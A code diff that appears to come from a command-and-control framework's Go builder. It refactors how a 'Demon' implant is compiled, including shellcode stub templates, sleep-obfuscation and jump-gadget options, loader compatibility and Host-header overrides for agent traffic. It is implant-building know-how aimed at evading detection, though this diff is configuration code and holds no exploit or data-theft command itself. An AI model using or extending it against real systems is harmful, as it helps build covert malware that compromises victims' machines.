@@ -269,6 +269,17 @@ func (b *Builder) Build() bool {
 	b.compilerOptions.Defines = append(b.compilerOptions.Defines, "CONFIG_BYTES="+array)
 
 	b.compilerOptions.Defines = append(b.compilerOptions.Defines, fmt.Sprintf("DEMON_MAGIC_VALUE=0x%x", uint32(agent.DEMON_MAGIC_VALUE)))
+	b.compilerOptions.Defines = append(b.compilerOptions.Defines, "DEMON_USE_CHACHA20=1")
+
+	if CrystalPalaceEnabled(b.config.Config) {
+		b.compilerOptions.Defines = append(b.compilerOptions.Defines, "DEMON_CRYSTAL_PALACE_COMPAT")
+		if len(b.compilerOptions.CFlags) > 0 {
+			b.compilerOptions.CFlags[0] += " -lkernel32"
+		}
+		if !b.silent {
+			b.SendConsoleMessage("Info", "Crystal Palace compat: GetProcAddress resolution enabled")
+		}
+	}
 
 	// Randomize HASH_KEY per build and regenerate Defines.h so every hash constant matches.
 	{
@@ -438,7 +449,7 @@ func (b *Builder) Build() bool {
 		logger.Debug("Compile dll and prepend shellcode to it.")
 
 		DllPayload := NewBuilder(b.compilerOptions.Config)
-		DllPayload.SetSilent(true)
+		DllPayload.SetSilent(b.silent)
 		DllPayload.ClientId = b.ClientId
 		DllPayload.SendConsoleMessage = b.SendConsoleMessage
 		DllPayload.config.Config = b.config.Config
@@ -458,7 +469,6 @@ func (b *Builder) Build() bool {
 
 			logger.Debug("Successful compiled Dll")
 			var (
-				ShellcodePath   string
 				DllPayloadBytes []byte
 				Shellcode       []byte
 			)
@@ -469,27 +479,57 @@ func (b *Builder) Build() bool {
 
 			b.SendConsoleMessage("Info", fmt.Sprintf("compiled core dll [%v bytes]", len(DllPayloadBytes)))
 
-			if b.config.Arch == ARCHITECTURE_X64 {
-				ShellcodePath = utils.GetTeamserverPath() + "/" + PayloadDir + "/Shellcode.x64.bin"
-			} else {
-				ShellcodePath = utils.GetTeamserverPath() + "/" + PayloadDir + "/Shellcode.x86.bin"
+			template := "default"
+			if b.config.Config != nil {
+				if v, ok := b.config.Config["ArtifactTemplate"].(string); ok {
+					if t := strings.TrimSpace(v); t != "" {
+						template = t
+					}
+				}
 			}
 
-			ShellcodeTemplate, err := os.ReadFile(ShellcodePath)
+			ShellcodeTemplate, err := LoadArtifactShellcodeStub(b.config.Arch, template)
 			if err != nil {
-				logger.Error("Couldn't read content of file: " + err.Error())
-				b.SendConsoleMessage("Error", "couldn't read content of file: "+err.Error())
+				logger.Error(err.Error())
+				b.SendConsoleMessage("Error", err.Error())
 				return false
 			}
+			b.SendConsoleMessage("Info", fmt.Sprintf("artifact loader template: %s", template))
 
 			Shellcode = append(ShellcodeTemplate, DllPayloadBytes...)
 			b.SendConsoleMessage("Info", fmt.Sprintf("shellcode payload [%v bytes]", len(Shellcode)))
+
+			if lay, err := ValidateShellcodeLayout(Shellcode, len(ShellcodeTemplate)); err != nil {
+				logger.Warn("shellcode layout: " + err.Error())
+				b.SendConsoleMessage("Warning", "shellcode layout check failed: "+err.Error())
+			} else {
+				lay.ArtifactTpl = template
+				msg := fmt.Sprintf("shellcode layout: stub=%d core=%d (PE at +%d)", lay.StubBytes, lay.CoreBytes, lay.PEOffset)
+				if lay.ImportDescs > 0 {
+					msg += fmt.Sprintf("; PE imports=%d (flat PIC core: v0.3)", lay.ImportDescs)
+				}
+				b.SendConsoleMessage("Info", msg)
+				if b.outputPath != "" {
+					_ = writeShellcodeSidecars(b.outputPath, lay, ShellcodeTemplate, DllPayloadBytes)
+				}
+			}
+
+			if CrystalPalaceEnabled(b.config.Config) {
+				if corePath, err := WriteCrystalPalaceCoreDLL(b.outputPath, DllPayloadBytes); err != nil {
+					b.SendConsoleMessage("Error", "Crystal Palace core DLL export failed: "+err.Error())
+				} else {
+					b.SendConsoleMessage("Info", fmt.Sprintf("Crystal Palace: core DLL %s (%d bytes); artifact stub %d bytes (see payloads/CrystalPalaceKit/README.md)", corePath, len(DllPayloadBytes), len(ShellcodeTemplate)))
+				}
+			}
 
 			b.preBytes = Shellcode
 
 			return true
 		}
-		break
+		if !b.silent {
+			b.SendConsoleMessage("Error", "core dll compile failed")
+		}
+		return false
 
 	}
 
@@ -608,6 +648,13 @@ func (b *Builder) Patch(ByteArray []byte) []byte {
 }
 
 func (b *Builder) PatchConfig() ([]byte, error) {
+	if b.config.Config != nil {
+		ApplyCrystalPalaceBuilderPreset(b.config.Config)
+		if CrystalPalaceEnabled(b.config.Config) && !b.silent {
+			b.SendConsoleMessage("Info", "Crystal Palace: indirect syscall and stack duplication disabled for external loader")
+		}
+	}
+
 	var (
 		DemonConfig        = packer.NewPacker(nil, nil)
 		ConfigSleep        int
@@ -738,41 +785,17 @@ func (b *Builder) PatchConfig() ([]byte, error) {
 	}
 
 	if val, ok := b.config.Config["Sleep Technique"].(string); ok && len(val) > 0 {
-		switch val {
-		case "WaitForSingleObjectEx":
-			ConfigObfTechnique = SLEEPOBF_NO_OBF
-			if !b.silent {
+		technique, err := ParseSleepMaskTechnique(val)
+		if err != nil {
+			return nil, err
+		}
+		ConfigObfTechnique = technique
+		if !b.silent {
+			if technique == SLEEPOBF_NO_OBF {
 				b.SendConsoleMessage("Info", "no sleep obfuscation has been specified")
+			} else {
+				b.SendConsoleMessage("Info", fmt.Sprintf("sleep mask: %s (id %d)", val, technique))
 			}
-			break
-
-		case "Foliage":
-			ConfigObfTechnique = SLEEPOBF_FOLIAGE
-			if !b.silent {
-				b.SendConsoleMessage("Info", "sleep obfuscation \"Foliage\" has been specified")
-			}
-			break
-
-		case "Ekko":
-			ConfigObfTechnique = SLEEPOBF_EKKO
-			if !b.silent {
-				b.SendConsoleMessage("Info", "sleep obfuscation \"Ekko\" has been specified")
-			}
-			break
-
-		case "Zilean":
-			ConfigObfTechnique = SLEEPOBF_ZILEAN
-			if !b.silent {
-				b.SendConsoleMessage("Info", "sleep obfuscation \"Zilean\" has been specified")
-			}
-			break
-
-		default:
-			ConfigObfTechnique = SLEEPOBF_NO_OBF
-			if !b.silent {
-				b.SendConsoleMessage("Info", "no sleep obfuscation has been specified")
-			}
-			break
 		}
 	} else {
 		return nil, errors.New("sleep Obfuscation technique is undefined")
@@ -781,27 +804,13 @@ func (b *Builder) PatchConfig() ([]byte, error) {
 	if val, ok := b.config.Config["Sleep Jmp Gadget"].(string); ok && len(val) > 0 {
 
 		if ConfigObfTechnique != SLEEPOBF_NO_OBF {
-			switch val {
-			case "jmp rax":
-				ConfigObfTechnique = SLEEPOBF_BYPASS_JMPRAX
-				if !b.silent {
-					b.SendConsoleMessage("Info", "sleep jump gadget \"jmp rax\" has been specified")
-				}
-				break
-
-			case "jmp rbx":
-				ConfigObfBypass = SLEEPOBF_BYPASS_JMPRBX
-				if !b.silent {
-					b.SendConsoleMessage("Info", "sleep jump gadget \"jmp rbx\" has been specified")
-				}
-				break
-
-			default:
-				ConfigObfBypass = SLEEPOBF_BYPASS_NONE
-				if !b.silent {
+			ConfigObfBypass = ParseSleepMaskJmpGadget(val)
+			if !b.silent {
+				if ConfigObfBypass == SLEEPOBF_BYPASS_NONE {
 					b.SendConsoleMessage("Info", "no sleep jump gadget has been specified")
+				} else {
+					b.SendConsoleMessage("Info", fmt.Sprintf("sleep jump gadget %q", val))
 				}
-				break
 			}
 		} else {
 			// if no sleep obfuscation technique has been specified then
@@ -1001,22 +1010,26 @@ func (b *Builder) PatchConfig() ([]byte, error) {
 		}
 		DemonConfig.AddWString(Config.Config.UserAgent)
 
+		hostHeader := Config.Config.HostHeader
+		if val, ok := b.config.Config["HostHeader"].(string); ok {
+			if hh := strings.TrimSpace(val); hh != "" {
+				hostHeader = hh
+			}
+		}
+
 		if len(Config.Config.Headers) == 0 {
-			if len(Config.Config.HostHeader) > 0 {
+			if hostHeader != "" {
 				DemonConfig.AddInt(2)
 				DemonConfig.AddWString("Content-type: */*")
-				DemonConfig.AddWString("Host: " + Config.Config.HostHeader)
+				DemonConfig.AddWString("Host: " + hostHeader)
 			} else {
 				DemonConfig.AddInt(1)
 				DemonConfig.AddWString("Content-type: */*")
 			}
 		} else {
-			if len(Config.Config.HostHeader) > 0 {
-				Config.Config.Headers = append(Config.Config.Headers, "Host: "+Config.Config.HostHeader)
-			}
-
-			DemonConfig.AddInt(len(Config.Config.Headers))
-			for _, headers := range Config.Config.Headers {
+			reqHeaders := handlers.AgentRequestHeaders(Config.Config.Headers, hostHeader)
+			DemonConfig.AddInt(len(reqHeaders))
+			for _, headers := range reqHeaders {
 				logger.Debug(headers)
 				DemonConfig.AddWString(headers)
 			}
@@ -1128,6 +1141,9 @@ func (b *Builder) Cmd(cmd string) bool {
 		if !b.silent {
 			b.SendConsoleMessage("Error", "couldn't compile implant: "+err.Error())
 			b.SendConsoleMessage("Error", "compile output: "+stderr.String())
+		}
+		if se := strings.TrimSpace(stderr.String()); se != "" {
+			logger.Error("compile stderr:\n" + se)
 		}
 		logger.Debug(cmd)
 		logger.Debug("StdErr:\n" + stderr.String())
